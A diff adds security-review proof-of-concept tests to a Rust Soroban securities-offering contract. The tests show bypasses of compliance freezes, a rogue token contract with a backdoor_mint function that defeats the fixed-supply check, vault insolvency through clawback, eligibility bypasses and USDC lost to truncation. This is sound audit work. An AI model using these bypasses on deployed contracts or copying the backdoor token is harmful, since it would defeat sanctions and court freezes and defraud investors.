@@ -844,3 +844,263 @@ fn combined_raise_takes_residents_and_accredited_investors() {
         Err(err(Error::InvalidTerms))
     );
 }
+
+// ------------------------------------------------ security review PoC tests
+
+#[contract]
+struct RogueToken;
+
+#[contractimpl]
+impl RogueToken {
+    pub fn __constructor(env: Env, fake_admin: Address) {
+        env.storage()
+            .instance()
+            .set(&symbol_short!("admin"), &fake_admin);
+    }
+    pub fn admin(env: Env) -> Address {
+        env.storage()
+            .instance()
+            .get(&symbol_short!("admin"))
+            .unwrap()
+    }
+    pub fn set_authorized(_env: Env, _id: Address, _authorize: bool) {}
+    pub fn trust(_env: Env, _id: Address) {}
+    pub fn mint(env: Env, to: Address, amount: i128) {
+        let prev: i128 = env.storage().persistent().get(&to).unwrap_or(0);
+        env.storage().persistent().set(&to, &(prev + amount));
+    }
+    pub fn backdoor_mint(env: Env, to: Address, amount: i128) {
+        let prev: i128 = env.storage().persistent().get(&to).unwrap_or(0);
+        env.storage().persistent().set(&to, &(prev + amount));
+    }
+    pub fn balance(env: Env, id: Address) -> i128 {
+        env.storage().persistent().get(&id).unwrap_or(0)
+    }
+}
+
+#[test]
+fn poc_f02_compliance_freeze_bypassed_by_authorize_and_claim() {
+    let s = setup();
+    let mut terms = reg_s(&s);
+    terms.lockup_until = DEADLINE + 1_000;
+    let id = open(&s, 10 * USDC, 200 * USDC, &terms);
+    let alice = investor(&s, 100 * USDC);
+    let bob = investor(&s, 100 * USDC);
+    s.offering.invest(&id, &alice, &(100 * USDC));
+    s.offering.invest(&id, &bob, &(100 * USDC));
+    s.offering.finalize(&id);
+
+    // Path A: Alice claims after lock-up, compliance freezes her, Alice calls
+    // authorize_holder() herself and immediately lifts the compliance freeze.
+    s.env.ledger().set_timestamp(DEADLINE + 1_000);
+    s.offering.claim_tokens(&id, &alice);
+    let reason = soroban_sdk::String::from_str(&s.env, "Court freeze");
+    s.offering.freeze_holder(&id, &alice, &reason);
+    assert!(!s.share_sac.authorized(&alice));
+
+    s.offering.authorize_holder(&id, &alice);
+    assert!(s.share_sac.authorized(&alice));
+
+    // Path B: Compliance freezes Bob BEFORE Bob claims tokens; claim_tokens()
+    // unconditionally re-authorizes Bob's wallet and delivers unlocked tokens.
+    s.offering.freeze_holder(&id, &bob, &reason);
+    assert!(!s.share_sac.authorized(&bob));
+    s.offering.claim_tokens(&id, &bob);
+    assert!(s.share_sac.authorized(&bob));
+    assert_eq!(s.share.balance(&bob), 100 * USDC);
+}
+
+#[test]
+fn poc_f02_claim_during_lockup_rearms_release_over_compliance_freeze() {
+    let s = setup();
+    let mut terms = reg_s(&s);
+    terms.lockup_until = DEADLINE + 1_000;
+    let id = open(&s, 10 * USDC, 100 * USDC, &terms);
+    let bob = investor(&s, 100 * USDC);
+    s.offering.invest(&id, &bob, &(100 * USDC));
+    s.offering.finalize(&id);
+
+    // Compliance freezes Bob before claim_tokens during lock-up.
+    let reason = soroban_sdk::String::from_str(&s.env, "Sanctions match");
+    s.offering.freeze_holder(&id, &bob, &reason);
+    assert!(!s.share_sac.authorized(&bob));
+
+    // Bob claims during lock-up: claim_tokens re-sets LockupFrozen = true.
+    s.offering.claim_tokens(&id, &bob);
+
+    // After lock-up ends, anyone can call release() and lift the compliance freeze.
+    s.env.ledger().set_timestamp(DEADLINE + 1_000);
+    s.offering.release(&id, &bob);
+    assert!(s.share_sac.authorized(&bob));
+}
+
+#[test]
+fn poc_f03_non_sac_token_bypasses_fixed_supply() {
+    let s = setup();
+    let rogue_id = s.env.register(RogueToken, (s.offering.address.clone(),));
+    let rogue = RogueTokenClient::new(&s.env, &rogue_id);
+
+    // open_raise accepts a custom contract that merely returns offering from admin().
+    let id = s.offering.open_raise(
+        &1,
+        &rogue_id,
+        &USDC,
+        &(100 * USDC),
+        &(100 * USDC),
+        &DEADLINE,
+        &reg_s(&s),
+    );
+    let a = investor(&s, 100 * USDC);
+    s.offering.invest(&id, &a, &(100 * USDC));
+    assert_eq!(s.offering.finalize(&id), RaiseState::Succeeded);
+
+    // Company received real USDC and can mint unbounded shares outside offering.
+    rogue.backdoor_mint(&s.company, &(1_000_000 * USDC));
+    assert_eq!(rogue.balance(&s.company), 1_000_000 * USDC);
+}
+
+#[test]
+fn poc_f04_compliance_freeze_and_clawback_target_vault() {
+    let s = setup();
+    let mut terms = reg_s(&s);
+    terms.lockup_until = DEADLINE + 1_000;
+    let id = open(&s, 10 * USDC, 200 * USDC, &terms);
+    let a = investor(&s, 100 * USDC);
+    let b = investor(&s, 100 * USDC);
+    s.offering.invest(&id, &a, &(100 * USDC));
+    s.offering.invest(&id, &b, &(100 * USDC));
+    s.offering.finalize(&id);
+
+    // Alice claims into the vault during lock-up.
+    s.offering.claim_tokens(&id, &a);
+    assert_eq!(s.vault.locked(&s.share.address, &a), 100 * USDC);
+    assert_eq!(s.share.balance(&s.vault.address), 100 * USDC);
+
+    let reason = soroban_sdk::String::from_str(&s.env, "Vault target");
+    // 1. Compliance claws back tokens directly from the vault without updating
+    // vault accounting, leaving vault insolvent (balance < locked).
+    s.offering
+        .clawback(&id, &s.vault.address, &(60 * USDC), &reason);
+    assert_eq!(s.share.balance(&s.vault.address), 40 * USDC);
+    assert_eq!(s.vault.locked(&s.share.address, &a), 100 * USDC);
+
+    // 2. Compliance freezes the vault address itself, blocking Bob's lock-up claim
+    // and blocking unfreeze_holder until lockup_until.
+    s.offering.freeze_holder(&id, &s.vault.address, &reason);
+    assert!(!s.share_sac.authorized(&s.vault.address));
+    assert!(s.offering.try_claim_tokens(&id, &b).is_err());
+    assert_eq!(
+        s.offering
+            .try_unfreeze_holder(&id, &s.vault.address, &reason),
+        Err(err(Error::LockedUp))
+    );
+}
+
+#[test]
+fn poc_f05_unfreeze_authorizes_ineligible_past_holder_cap() {
+    let s = setup();
+    let mut terms = reg_s(&s);
+    terms.max_holders = 1;
+    let id = open(&s, 10 * USDC, 100 * USDC, &terms);
+    let a = investor(&s, 10 * USDC);
+    s.offering.invest(&id, &a, &(10 * USDC));
+    s.env.ledger().set_timestamp(DEADLINE);
+    s.offering.finalize(&id);
+
+    // Stranger has no gate eligibility and holder cap (1) is already full.
+    let ineligible = Address::generate(&s.env);
+    assert_eq!(
+        s.offering.try_authorize_holder(&id, &ineligible),
+        Err(err(Error::NotEligible))
+    );
+
+    // unfreeze_holder authorizes the ineligible stranger without incrementing holders.
+    let reason = soroban_sdk::String::from_str(&s.env, "Override");
+    s.offering.unfreeze_holder(&id, &ineligible, &reason);
+    assert!(s.share_sac.authorized(&ineligible));
+    assert_eq!(s.offering.raise(&id).holders, 1);
+}
+
+#[test]
+fn poc_f08_small_holder_gains_permanent_506c_eligibility() {
+    let s = setup();
+    let mut terms = reg_d(&s);
+    terms.exemption = Exemption::RegSAnd506c;
+    terms.verifier = None;
+    let id = open(&s, 10 * USDC, 1_000_000 * USDC, &terms);
+
+    // Alice invests only 10 USDC (far below $200,000) via Reg S.
+    let alice = investor(&s, 10 * USDC);
+    s.offering.invest(&id, &alice, &(10 * USDC));
+    s.env.ledger().set_timestamp(DEADLINE);
+    s.offering.finalize(&id);
+    s.offering.claim_tokens(&id, &alice);
+    assert!(!s.share_sac.authorized(&alice));
+
+    // Alice's Reg S gate eligibility is later revoked (e.g. moved to the US).
+    s.gate.set(&alice, &false);
+    s.env.ledger().set_timestamp(DEADLINE + YEAR);
+    assert_eq!(
+        s.offering.try_release(&id, &alice),
+        Err(err(Error::NotEligible))
+    );
+
+    // Permissionless self_certify() flips met_minimum = true despite only $10 invested.
+    s.offering
+        .self_certify(&alice, &BytesN::from_array(&s.env, &[1; 32]), &false);
+    s.offering.release(&id, &alice);
+    assert!(s.share_sac.authorized(&alice));
+}
+
+#[test]
+fn poc_f09_offering_ttl_shorter_than_lockup() {
+    use soroban_sdk::testutils::storage::Persistent as _;
+    let s = setup();
+    let id = open(&s, 10 * USDC, 100 * USDC, &reg_d(&s));
+    let alice = Address::generate(&s.env);
+    s.usdc_admin.mint(&alice, &(10 * USDC));
+    s.offering
+        .attest_accredited(&s.verifier, &alice, &(DEADLINE + YEAR));
+    s.offering.invest(&id, &alice, &(10 * USDC));
+    s.env.ledger().set_timestamp(DEADLINE);
+    s.offering.finalize(&id);
+    s.offering.claim_tokens(&id, &alice);
+
+    let (token_ttl, frozen_ttl) = s.env.as_contract(&s.offering.address, || {
+        let p = s.env.storage().persistent();
+        (
+            p.get_ttl(&DataKey::TokenRaise(s.share.address.clone())),
+            p.get_ttl(&DataKey::LockupFrozen(id, alice.clone())),
+        )
+    });
+    // Both entries only get a 14-day TTL despite a mandatory 365-day Reg D lock-up.
+    assert_eq!(token_ttl, TTL_EXTEND_TO);
+    assert_eq!(frozen_ttl, TTL_EXTEND_TO);
+    assert!(frozen_ttl < 365 * DAY_IN_LEDGERS);
+}
+
+#[test]
+fn poc_f11_zero_token_truncation_loses_usdc() {
+    let s = setup();
+    // Price = 100 USDC per token, min_ticket = 0.
+    let id = s.offering.open_raise(
+        &1,
+        &s.share.address,
+        &(100 * USDC),
+        &(100 * USDC),
+        &(200 * USDC),
+        &DEADLINE,
+        &reg_s(&s),
+    );
+    let whale = investor(&s, 100 * USDC);
+    let small = investor(&s, 5);
+    s.offering.invest(&id, &whale, &(100 * USDC));
+    s.offering.invest(&id, &small, &5);
+
+    s.env.ledger().set_timestamp(DEADLINE);
+    assert_eq!(s.offering.finalize(&id), RaiseState::Succeeded);
+    // Small investor's 5 stroops went to the company, but 5 * TOKEN_UNIT / (100 * TOKEN_UNIT) == 0.
+    assert_eq!(s.offering.claim_tokens(&id, &small), 0);
+    assert_eq!(s.share.balance(&small), 0);
+    assert_eq!(s.offering.contribution(&id, &small), 0);
+}
